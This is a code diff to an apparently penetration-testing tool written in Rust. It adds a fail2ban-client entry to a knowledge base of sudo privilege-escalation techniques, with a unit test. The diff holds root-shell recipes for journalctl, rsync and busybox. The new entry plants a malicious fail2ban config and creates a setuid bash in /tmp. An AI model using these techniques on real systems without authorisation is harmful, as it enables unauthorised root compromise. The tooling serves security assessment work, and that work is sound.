@@ -808,6 +808,12 @@ const SUDO_KB: &[KbEntry] = &[
     kb("journalctl", "journalctl", "", "journalctl pages its output as root: type !/bin/sh"),
     kb("rsync", "rsync", r#"-e 'sh -c "sh 0<&2 1>&2"' 127.0.0.1:/dev/null"#, "rsync's -e transport command runs through a shell as root"),
     kb("busybox", "busybox", "sh", "busybox sh starts a root shell"),
+    kb(
+        "fail2ban-client",
+        "fail2ban-client",
+        "-c /tmp/.conch-f2b -v restart",
+        "write an attacker-owned config dir (fail2ban.conf, jail.local with an enabled jail, action.d/x.conf whose actionstart runs /bin/sh) and run fail2ban-client -c DIR -v restart: the root fail2ban server executes actionstart as root (e.g. copy /bin/bash to /tmp, chmod 4755 it, then run it with -p)",
+    ),
 ];
 
 /// SUID escalations: `<suid-path> <args>` keeps euid 0 and spawns a shell.
@@ -2962,6 +2968,43 @@ mod tests {
             .unwrap();
         assert_eq!(ls.confidence, "low");
         assert_eq!(ls.command, "sudo /bin/ls");
+    }
+
+    #[test]
+    fn fail2ban_client_sudo_rule_is_in_the_knowledge_base() {
+        let out = "=== sudo_version ===\nSudo version 1.9.13p3\n=== sudo_list ===\nUser bob may run the following commands on billing:\n    (ALL) NOPASSWD: /usr/bin/fail2ban-client\n";
+        let r = parse_report("s1", "unix", vec![chk("sudo", out)]);
+        assert_eq!(
+            r.summary.sudo_rules,
+            vec!["(ALL) NOPASSWD: /usr/bin/fail2ban-client".to_string()]
+        );
+        let a = analyze(&r);
+        let c = a
+            .candidates
+            .iter()
+            .find(|c| c.title == "sudo fail2ban-client (NOPASSWD)")
+            .unwrap_or_else(|| {
+                panic!(
+                    "missing fail2ban-client candidate: {:?}",
+                    a.candidates.iter().map(|c| &c.title).collect::<Vec<_>>()
+                )
+            });
+        assert_eq!(c.vector, "sudo");
+        assert_eq!(c.confidence, "high");
+        assert!(
+            c.command
+                .contains("sudo /usr/bin/fail2ban-client -c /tmp/.conch-f2b -v restart"),
+            "{}",
+            c.command
+        );
+        assert!(c.why.contains("actionstart"), "{}", c.why);
+        assert!(c
+            .reference
+            .contains("gtfobins.github.io/gtfobins/fail2ban-client"));
+        assert!(!a
+            .candidates
+            .iter()
+            .any(|c| c.title.contains("not in built-in table")));
     }
 
     #[test]
